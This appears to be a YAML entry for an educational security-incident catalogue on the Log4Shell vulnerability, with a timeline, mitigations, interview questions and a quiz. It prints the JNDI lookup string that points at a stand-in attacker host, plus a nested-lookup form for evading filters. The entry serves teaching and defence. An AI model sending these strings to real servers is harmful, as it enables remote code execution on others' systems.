@@ -1,0 +1,213 @@
+id: log4shell-2021
+title: Log4Shell (CVE-2021-44228)
+tagline: Logging a single string like ${jndi:ldap://...} could make a Java server download and run an attacker's code.
+date: 2021-12-09
+date_precision: day
+type: vulnerability
+companies: [Apache Software Foundation, Alibaba Cloud]
+technologies: [Java, Log4j, JNDI, LDAP]
+root_causes: [injection / unsafe parsing, insecure defaults]
+severity: 5
+difficulty: beginner
+depth_quick: |
+  In December 2021, a flaw nicknamed **Log4Shell** was found in **Log4j**, a library that huge numbers of Java programs use to write log messages.
+
+  Log4j had a feature that looked for special codes inside log text and filled them in. One code, `${jndi:...}`, told Log4j to **fetch something from a server on the internet** and load it. Programs often log things users send, like a username or browser name. So an attacker could just **type that code** into a chat box or web request, and when the server logged it, the server would download and run the attacker's code.
+
+  It was easy to exploit and present in a vast amount of software, from cloud services to Minecraft servers. The US cybersecurity agency's director called it one of the most serious flaws she had seen.
+
+  **The lesson:** never interpret user data as instructions, and know which libraries are inside your software.
+depth_engineer: |
+  **The feature.** By default, Log4j 2 performed **lookups**: when logging a string, it replaced expressions like `${prefix:name}`, for example `${java:version}`. One supported prefix was **JNDI** (Java Naming and Directory Interface), which can fetch objects from directory services including **LDAP** servers anywhere on the internet.
+
+  **The exploit.** If attacker-controlled text reached a log call, a string like `${jndi:ldap://attacker.example/a}` made Log4j contact the attacker's LDAP server and load the returned Java object data. That gives **remote code execution** with the app's privileges. Common vectors: the URL, the `User-Agent` header, form fields, and chat messages. Even data logged later by internal systems could trigger it.
+
+  **Evasion.** Simple filters blocking `${jndi` were bypassed with nested lookups such as `${${lower:j}ndi:...}`.
+
+  **Versions and fixes:**
+  - Affected: Log4j2 **2.0-beta9 through 2.15.0** (excluding security releases 2.12.2, 2.12.3 and 2.3.1), per NVD. The flaw had existed since **2013**.
+  - **2.15.0** restricted lookup servers and protocols. A related flaw, **CVE-2021-45046**, led to **2.16.0**, which disabled JNDI by default and removed message lookups. Then **2.17.0** fixed a denial-of-service bug (CVE-2021-45105).
+  - Where patching wasn't possible, **blocking outbound traffic** from servers stopped the second stage (fetching the payload).
+
+  **Discovery.** Reported privately to Apache by **Chen Zhaojun** of Alibaba Cloud's security team on 24 November 2021. Cloudflare's CEO said scanning or exploitation evidence went back to **1 December**, before public disclosure.
+
+  **Interview takeaway:** "feature-rich" parsing of untrusted data is an injection risk. Inventory dependencies (SBOM), patch transitive dependencies fast, and restrict outbound network access.
+depth_deep: |
+  ### Timeline (Wikipedia, NVD, CISA)
+
+  - **2013:** the vulnerable lookup behaviour enters Log4j 2.
+  - **24 November 2021:** Chen Zhaojun (Alibaba Cloud) privately reports to Apache.
+  - **1 December 2021:** earliest evidence of scanning or exploitation, per Cloudflare's CEO.
+  - **6 December 2021:** fix released in Log4j 2.15.0-rc1.
+  - **9 December 2021:** public disclosure. The name "Log4Shell" is coined by Free Wortley of LunaSec.
+  - **10 December 2021:** CVE-2021-44228 published; added to CISA's KEV catalogue the same day. Apache rates it CVSS **10.0**. Botnets including Muhstik, Mirai and Tsunami start scanning.
+  - **15 December:** Check Point reports Iran-backed hackers attempting to breach Israeli targets.
+  - **17 December:** CISA issues Emergency Directive 22-02 requiring federal civilian agencies to mitigate. Ransomware group Conti is observed using the flaw.
+  - **20 December:** per Wiz and EY, only about 45% of vulnerable cloud workloads are patched on average.
+  - **24 December:** deadline for US federal civilian agencies to patch.
+
+  ### Scale
+
+  - Potentially "hundreds of millions of devices" (CISA's Jen Easterly).
+  - Wiz and EY: **93% of enterprise cloud environments** affected.
+  - Affected services included AWS, Cloudflare, iCloud, Minecraft: Java Edition, Steam and Tencent QQ (Wikipedia).
+  - Check Point observed attempted attacks on over 40% of business networks internationally.
+
+  ### Government responses (Wikipedia)
+
+  - Germany's BSI: highest threat level, an "extremely critical threat situation."
+  - The Canada Revenue Agency temporarily shut online services, and Quebec closed almost 4,000 websites as a precaution.
+  - China suspended Alibaba Cloud as a threat intelligence partner for six months for not reporting to the government in time.
+  - The US FTC said it would pursue companies that failed to take reasonable steps to update Log4j.
+
+  ### Why it spread so far
+
+  Log4j was often a **transitive dependency**, pulled in by other libraries and products, so many organisations didn't know they had it. Finding every copy, including inside vendor appliances, took weeks or months.
+
+  ### Quote
+
+  > "One of the most serious I've seen in my entire career, if not the most serious." (Jen Easterly, CISA director)
+replay_steps:
+  - order: 1
+    time: Since 2013
+    component: Log4j 2
+    component_kind: package
+    state: degraded
+    caption: Log4j performs ${...} lookups in logged text by default, including JNDI lookups to remote LDAP servers.
+    connections: [Java application]
+  - order: 2
+    time: Attack
+    component: Attacker
+    component_kind: attacker
+    state: compromised
+    caption: The attacker sends ${jndi:ldap://attacker/a} in a header, URL, username or chat message.
+    connections: [Java application]
+    quick: true
+  - order: 3
+    time: Attack
+    component: Java application
+    component_kind: server
+    state: compromised
+    caption: The app logs the input as usual, and Log4j sees the lookup and contacts the attacker's LDAP server.
+    connections: [Attacker LDAP server]
+  - order: 4
+    time: Attack
+    component: Attacker LDAP server
+    component_kind: attacker
+    state: compromised
+    caption: The server replies with Java object data that the application loads and executes, giving remote code execution.
+    connections: [Java application]
+    quick: true
+  - order: 5
+    time: Dec 10, 2021+
+    component: Internet
+    component_kind: network
+    state: failing
+    caption: Botnets mass-scan for vulnerable servers. Crypto-miners, backdoors and ransomware follow.
+    connections: []
+  - order: 6
+    time: Dec 6–18, 2021
+    component: Log4j 2
+    component_kind: package
+    state: recovering
+    caption: Releases 2.15, 2.16 and 2.17 restrict, then disable, JNDI lookups and fix follow-up bugs.
+    connections: []
+    quick: true
+  - order: 7
+    time: Weeks–months
+    component: Java application
+    component_kind: server
+    state: recovering
+    caption: Organisations hunt for every copy, including transitive and vendor ones, patch, and block outbound traffic where they can't.
+    connections: []
+    quick: true
+impact:
+  affected: Java applications using Log4j 2.0-beta9 to 2.15.0, potentially hundreds of millions of devices; 93% of enterprise cloud environments per Wiz/EY; services including AWS, iCloud, Steam and Minecraft.
+  duration: Vulnerable since 2013; disclosed 9 December 2021; patching and hunting took weeks to months.
+  cost: not disclosed
+lessons:
+  - Never interpret untrusted input as instructions, even in a logging library.
+  - Powerful features should be off by default (2.16.0 disabled JNDI lookups).
+  - Know your dependencies, including transitive ones; keep a software bill of materials.
+  - Egress filtering breaks many exploit chains that need to fetch a payload.
+  - String-matching filters are easy to bypass; fix the root cause.
+interview_questions:
+  - type: security
+    question: Explain how Log4Shell works and why it was so easy to exploit.
+    model_answer: |
+      Log4j 2 performed lookups on logged strings by default, including ${jndi:...}, which could fetch Java objects from remote LDAP servers. Applications commonly log attacker-controlled data such as headers, URLs and usernames. Sending ${jndi:ldap://attacker/x} caused the server to connect to the attacker's LDAP server and load the returned Java object data, leading to remote code execution. It was easy because nothing beyond getting a string logged was needed, and Log4j was everywhere, often as a hidden transitive dependency.
+    key_points:
+      - Default lookups on logged strings
+      - JNDI/LDAP remote loading
+      - Attacker data commonly logged
+      - Ubiquity and transitive dependencies
+  - type: system design
+    question: A critical vulnerability is announced in a library that might be anywhere in your company's software. How do you find and fix every instance?
+    model_answer: |
+      Use a software bill of materials and dependency scanning across repositories, build artifacts and container images, including transitive dependencies and shaded JARs. Scan running hosts for the library files. Ask vendors about their products. Prioritise internet-facing systems. Deploy temporary mitigations (WAF rules, config flags, egress blocking) while patching. Track progress centrally and verify with scanning. Afterwards, invest in continuous SBOM generation so the next search takes hours, not weeks.
+    key_points:
+      - SBOM and dependency scanning, including transitive
+      - Runtime host and image scanning
+      - Vendor inquiry
+      - Mitigate while patching; track centrally
+  - type: security
+    question: Why weren't WAF rules that blocked "${jndi" enough to stop Log4Shell?
+    model_answer: |
+      Log4j evaluated nested lookups, so attackers could build the string at log time, for example ${${lower:j}ndi:...}, which slips past simple pattern matching. Payloads could also arrive through non-HTTP channels or be logged later by internal systems the WAF never sees. WAF rules buy time, but the real fixes are upgrading Log4j (or disabling lookups) and blocking outbound connections so the payload can't be fetched.
+    key_points:
+      - Nested lookups obfuscate payloads
+      - Non-HTTP and deferred logging paths
+      - Upgrade or disable lookups
+      - Egress filtering as defence in depth
+quiz:
+  - question: What feature of Log4j made Log4Shell possible?
+    options:
+      - Log file compression
+      - Message lookup substitution, including ${jndi:...} lookups to remote servers
+      - Automatic log deletion
+      - Encrypted logging
+    answer: 1
+    explanation: Log4j replaced ${...} expressions in logged text, and JNDI lookups could load remote Java objects.
+  - question: How could an attacker typically trigger it?
+    options:
+      - Physical access to the server
+      - Sending a crafted string that the application logs, such as in a User-Agent header
+      - Guessing the admin password
+      - Installing a browser extension
+    answer: 1
+    explanation: Any attacker-controlled text that reached a log call could trigger the lookup.
+  - question: What CVSS score did Apache give CVE-2021-44228?
+    options:
+      - "5.0"
+      - "7.5"
+      - "9.1"
+      - "10.0"
+    answer: 3
+    explanation: Apache rated it 10.0, the maximum.
+  - question: What did Log4j 2.16.0 change?
+    options:
+      - Added more lookups
+      - Disabled JNDI features and removed support for message lookups by default
+      - Removed logging
+      - Required a paid licence
+    answer: 1
+    explanation: 2.16.0 addressed the related CVE-2021-45046 by disabling JNDI and message lookups.
+go_deeper:
+  - title: Log4Shell
+    url: https://en.wikipedia.org/wiki/Log4Shell
+    type: article
+    source: Wikipedia
+    checked: 2026-11-25
+sources:
+  - title: CVE-2021-44228 Detail
+    url: https://nvd.nist.gov/vuln/detail/cve-2021-44228
+    type: advisory
+    source: NIST National Vulnerability Database
+    checked: 2026-11-25
+  - title: Apache Log4j Vulnerability Guidance
+    url: https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance
+    type: advisory
+    source: CISA
+    checked: 2026-11-25
+status: published
+reviewed_by_owner: false
